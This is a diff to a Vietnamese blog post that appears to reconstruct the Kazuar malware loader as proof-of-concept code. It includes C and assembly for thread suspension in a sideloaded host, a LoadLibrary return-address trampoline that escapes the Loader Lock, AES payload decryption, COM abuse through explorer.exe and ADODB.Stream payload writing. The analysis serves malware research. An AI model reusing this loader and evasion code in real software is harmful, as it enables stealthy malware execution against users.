@@ -119,21 +119,32 @@ Trong một `process` Windows, hiếm khi chỉ có một `thread` chạy đơn 
 
 ```c
 // src/poc/thread_suspend.c: Đóng băng các thread khác cùng process để tránh race condition
-if (te.th32OwnerProcessID == dwPid && te.th32ThreadID != dwTid) {
-    HANDLE hThread = OpenThread(THREAD_SUSPEND_RESUME, FALSE, te.th32ThreadID);
-    if (hThread) {
-        if (SuspendThread(hThread) != (DWORD)-1) {
-            g_SuspendedThreads[g_SuspendedCount++] = hThread;
-        } else {
-            CloseHandle(hThread);
-        }
+BOOL SuspendOtherThreads() {
+    DWORD dwPid = GetCurrentProcessId();
+    DWORD dwTid = GetCurrentThreadId();
+    HANDLE hSnap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if (hSnap == INVALID_HANDLE_VALUE) return FALSE;
+
+    THREADENTRY32 te = { .dwSize = sizeof(THREADENTRY32) };
+    if (Thread32First(hSnap, &te)) {
+        do {
+            if (te.th32OwnerProcessID == dwPid && te.th32ThreadID != dwTid) {
+                HANDLE hThread = OpenThread(THREAD_SUSPEND_RESUME, FALSE, te.th32ThreadID);
+                if (hThread) {
+                    SuspendThread(hThread);
+                    CloseHandle(hThread);
+                }
+            }
+        } while (Thread32Next(hSnap, &te));
     }
+    CloseHandle(hSnap);
+    return TRUE;
 }
 ```
 
 **Code Breakdown (`src/poc/thread_suspend.c`):**
 * **Block 1 (Snapshot & Filter)**: Windows không có API chụp danh sách thread riêng cho một `process`, nên code phải quét toàn hệ thống rồi tự lọc đúng các `thread` thuộc `hpbprndi.exe` và loại trừ chính `thread` hiện tại để không tự treo mình.
-* **Block 2 (Save & Restore)**: Mỗi `thread` bị tạm dừng đều được giữ lại `handle` trong mảng tĩnh để cuối `DllMain` có thể đánh thức lại đầy đủ, đảm bảo host process không bị đứng sau khi nạp DLL.
+* **Block 2 (Stateless Suspend & Close)**: Sau khi gọi `SuspendThread`, `handle` được đóng ngay thay vì phải giữ mảng toàn cục; đến cuối `DllMain`, `ResumeOtherThreads()` sẽ chụp lại snapshot tương tự để đánh thức mọi `thread` còn lại.
     
 
 ### Step 2: Patchless ETW & AMSI Bypass (`src/poc/evasion_etw_amsi.c`)
@@ -203,17 +214,28 @@ Bài toán hóc búa nhất của Stage 1 là làm sao chạy toàn bộ payload
 <img src="/assets/images/blogs/kazuar/img_07.png" alt="Memory &amp; Stack Layout: 13-Byte Trampoline &amp; Clean Return" style="width: 100%;">
 
 ```c
-// src/poc/control_flow.c: Stack walk tìm return address của LoadLibrary* và ghi 13B trampoline
+// src/poc/control_flow.c: Quét signature 0x50 0x56, stack walk và ghi/gỡ 13B trampoline
+LPVOID SearchTargetAddress(LPCVOID lpStart) {
+    BYTE buf[32];
+    if (memcpy_s(buf, sizeof(buf), lpStart, sizeof(buf)) != 0) return NULL;
+    UINT_PTR addr = (UINT_PTR)lpStart;
+    for (SIZE_T i = 0; i < sizeof(buf); i++) {
+        if (buf[i] == 0x50 && i + 1 < sizeof(buf) && buf[i + 1] == 0x56)
+            return (LPVOID)addr; // Tìm thấy PUSH RAX; PUSH RSI
+        addr++;
+    }
+    return NULL;
+}
+
+// StackWalk64 tìm return address của LoadLibraryA/W/ExA/ExW
 while (TRUE) {
     BOOL ok = StackWalk64(IMAGE_FILE_MACHINE_AMD64, hProcess, hThread, &sf, &context,
                           NULL, (void*)funcs.pSymFunctionTableAccess64,
                           (void*)funcs.pSymGetModuleBase64, NULL);
     if (sf.AddrPC.Offset == 0) break;
-
     if (SymFromAddr(hProcess, sf.AddrPC.Offset, &disp, pSym)) {
-        // Khớp LoadLibraryA / LoadLibraryW / LoadLibraryExA / LoadLibraryExW
         if (strcmp(pSym->Name, szLoadLibraries[i]) == 0) {
-            result = sf.AddrReturn.Offset; // Địa chỉ lệnh kế tiếp trong caller
+            result = sf.AddrReturn.Offset; // Return address nằm trong caller
             break;
         }
     }
@@ -232,36 +254,47 @@ VirtualProtect(lpPatch, 13, dwOld, &dwDummy);
 ```asm
 ; src/poc/target.asm: Hai pha thực thi trong TargetFunction
 TargetFunction PROC
-    cmp qword ptr [g_lpSavedBytes], 0
+    push rbp
+    mov rbp, rsp
+    sub rsp, 20h
+    mov rax, g_lpSavedBytes
+    test rax, rax
     jz get_near_target_address
-    cmp qword ptr [g_pReturnLoadLibrary], 0
-    jz get_near_target_address
-    jmp target_address
-
+    mov rax, g_pReturnLoadLibrary
+    test rax, rax
+    jnz target_address
 get_near_target_address:
+    push rax
     call next_instr
 next_instr:
-    pop rax                        ; Lấy địa chỉ hiện tại trong .text làm mốc tìm 0x50 0x56
-    mov [g_pNearTargetAddress], rax
-    ret
-
+    pop rax                        ; Lấy địa chỉ runtime trong .text làm mốc tìm 0x50 0x56
+    mov g_pNearTargetAddress, rax
+    pop rax
+    jmp epilogue
 target_address:
     push rax                       ; Opcode 0x50 (SearchTargetAddress quét tìm cặp byte này)
     push rsi                       ; Opcode 0x56
-    sub rsp, 28h
-    mov [rsp+20h], r8
-    mov [rsp+28h], r9
-
-    mov rcx, [g_lpSavedBytes]      ; Gỡ ngay 13 bytes trampoline để không để lại hook trên RAM
-    mov rdx, [g_pReturnLoadLibrary]
+    sub rsp, 8
+    push r8
+    push r9
+    sub rsp, 20h
+    mov rdx, g_pReturnLoadLibrary
+    mov rcx, g_lpSavedBytes
     mov r8d, 0Dh
-    call UnhookAtAddress
-
+    call UnhookAtAddress           ; Khôi phục ngay 13 bytes gốc
     call MainRedirectTargetFunction ; Chạy ExecuteStage1Payload() bên ngoài Loader Lock
-    ...
-    mov rax, [g_pReturnLoadLibrary] ; Ghi đè return address trên stack để quay về đúng caller
-    mov [rsp+8h], rax
+    mov rax, g_pReturnLoadLibrary
+    add rsp, 20h
+    pop r9
+    pop r8
+    add rsp, 8
+    pop rsi
+    mov [rsp+8h], rax              ; Ghi đè return address trên stack để quay về caller
     pop rax
+    ret
+epilogue:
+    add rsp, 20h
+    pop rbp
     ret
 TargetFunction ENDP
 ```
@@ -296,11 +329,19 @@ BCryptCreateHash(hAlg, &hHash, NULL, 0, NULL, 0, 0);
 BCryptHashData(hHash, (PUCHAR)seed, cbSeed, 0);
 BCryptFinishHash(hHash, pIV, 16, 0);  // 16-byte IV
 
-// Giải mã AES-256-CBC bằng Windows CNG
+// Giải mã AES-256-CBC 2 lượt bằng Windows CNG
 BCryptOpenAlgorithmProvider(&hAes, BCRYPT_AES_ALGORITHM, NULL, 0);
 BCryptSetProperty(hAes, BCRYPT_CHAINING_MODE, (PUCHAR)BCRYPT_CHAIN_MODE_CBC,
                   sizeof(BCRYPT_CHAIN_MODE_CBC), 0);
 BCryptGenerateSymmetricKey(hAes, &hKey, NULL, 0, key, 32, 0);
+
+// Lượt 1: truyền pbOutput = NULL để lấy kích thước plaintext cần cấp phát
+memcpy(ivCopy, iv, 16);
+BCryptDecrypt(hKey, pEncrypted, cbFile, NULL, ivCopy, 16, NULL, 0, &cbPlaintext, BCRYPT_BLOCK_PADDING);
+
+// Lượt 2: reset ivCopy rồi giải mã thật vào vùng nhớ heap
+*ppDecrypted = (BYTE*)HeapAlloc(GetProcessHeap(), 0, cbPlaintext);
+memcpy(ivCopy, iv, 16);
 BCryptDecrypt(hKey, pEncrypted, cbFile, NULL, ivCopy, 16, *ppDecrypted,
               cbPlaintext, pcbDecrypted, BCRYPT_BLOCK_PADDING);
 ```
@@ -364,7 +405,17 @@ WmiExecMethod(pSvc, L"SetStringValue", HKCU, ips, L"ThreadingModel", L"Both");
 <img src="/assets/images/blogs/kazuar/img_04.png" alt="COM Abuse: Folder Creation via explorer.exe (com_folder.c)" style="width: 100%;">
 
 ```c
-// src/poc/com_folder.c: Đi qua chuỗi IDispatch để explorer.exe tạo thư mục qua LRPC
+// src/poc/com_folder.c: Helper late-binding IDispatch và chuỗi gọi tới explorer.exe
+static HRESULT DispatchGet(IDispatch* pDisp, LPCWSTR wszName, VARIANT* pArgs, UINT cArgs, VARIANT* pResult) {
+    DISPID dispid;
+    OLECHAR* name = (OLECHAR*)wszName;
+    HRESULT hr = pDisp->lpVtbl->GetIDsOfNames(pDisp, &IID_NULL, &name, 1, LOCALE_USER_DEFAULT, &dispid);
+    if (FAILED(hr)) return hr;
+    DISPPARAMS params = { pArgs, NULL, cArgs, 0 };
+    WORD wFlags = (cArgs > 0) ? DISPATCH_METHOD : DISPATCH_PROPERTYGET;
+    return pDisp->lpVtbl->Invoke(pDisp, dispid, &IID_NULL, LOCALE_USER_DEFAULT, wFlags, &params, pResult, NULL, NULL);
+}
+
 CoInitialize(NULL);
 CoCreateInstance(&CLSID_ShellWindows, NULL, CLSCTX_LOCAL_SERVER, &IID_IShellWindows, (LPVOID*)&pSW);
 
@@ -394,7 +445,16 @@ Sau khi đã có đăng ký `ADODB.Stream` trong `HKCU` và thư mục đích do
 <img src="/assets/images/blogs/kazuar/img_08.png" alt="Structs &amp; Registry Layout: WMI 64-bit, HKCU &amp; SAFEARRAY" style="width: 100%;">
 
 ```c
-// src/adodb_stream.c: Ghi payload nhị phân qua ADODB.Stream bằng DispatchPutI4 & DispatchCall
+// src/adodb_stream.c: Helper ghi thuộc tính IDispatch và quy trình ghi file qua ADODB.Stream
+static HRESULT DispatchPutI4(IDispatch* p, LPCWSTR prop, LONG val) {
+    DISPID id, putId = DISPID_PROPERTYPUT;
+    OLECHAR* name = (OLECHAR*)prop;
+    p->lpVtbl->GetIDsOfNames(p, &IID_NULL, &name, 1, LOCALE_USER_DEFAULT, &id);
+    VARIANT v; v.vt = VT_I4; v.lVal = val;
+    DISPPARAMS dp = { &v, &putId, 1, 1 };
+    return p->lpVtbl->Invoke(p, id, &IID_NULL, LOCALE_USER_DEFAULT, DISPATCH_PROPERTYPUT, &dp, NULL, NULL, NULL);
+}
+
 CoCreateInstance(&clsid, NULL, CLSCTX_INPROC_SERVER, &IID_IDispatch, (LPVOID*)&pStream);
 DispatchPutI4(pStream, L"Type", 1);          // adTypeBinary
 DispatchPutI4(pStream, L"Mode", 3);          // adModeReadWrite
@@ -469,15 +529,27 @@ for (int i = 0; i < 3; i++) {
 Sau khi Stage 1 hoàn tất việc thiết lập và chuyển giao, toàn bộ các `thread` bị đóng băng từ Step 1 được đánh thức lại bằng `ResumeOtherThreads()` để process host `hpbprndi.exe` tiếp tục vận hành bình thường mà không bị treo. Lưu ý về mặt cài đặt trong `src/dllmain.c`: `ResumeOtherThreads()` được gọi ở nhãn `done:` ngay cuối `DllMain` (sau khi Step 3 đã gắn xong hook trả về của `LoadLibrary`), nhằm đảm bảo các `thread` khác hoạt động lại an toàn trước khi `LoadLibrary` quay về `hpbprndi.exe`.
 
 ```c
-// src/poc/thread_suspend.c: Mở đóng băng các thread đã lưu trong g_SuspendedThreads
-void ResumeOtherThreads(void) {
-    for (DWORD i = 0; i < g_SuspendedCount; i++) {
-        if (g_SuspendedThreads[i]) {
-            ResumeThread(g_SuspendedThreads[i]);
-            CloseHandle(g_SuspendedThreads[i]);
-        }
+// src/poc/thread_suspend.c: Chụp lại snapshot thread cùng PID và gọi ResumeThread
+BOOL ResumeOtherThreads() {
+    DWORD dwPid = GetCurrentProcessId();
+    DWORD dwTid = GetCurrentThreadId();
+    HANDLE hSnap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if (hSnap == INVALID_HANDLE_VALUE) return FALSE;
+
+    THREADENTRY32 te = { .dwSize = sizeof(THREADENTRY32) };
+    if (Thread32First(hSnap, &te)) {
+        do {
+            if (te.th32OwnerProcessID == dwPid && te.th32ThreadID != dwTid) {
+                HANDLE hThread = OpenThread(THREAD_SUSPEND_RESUME, FALSE, te.th32ThreadID);
+                if (hThread) {
+                    ResumeThread(hThread);
+                    CloseHandle(hThread);
+                }
+            }
+        } while (Thread32Next(hSnap, &te));
     }
-    g_SuspendedCount = 0;
+    CloseHandle(hSnap);
+    return TRUE;
 }
 ```
 
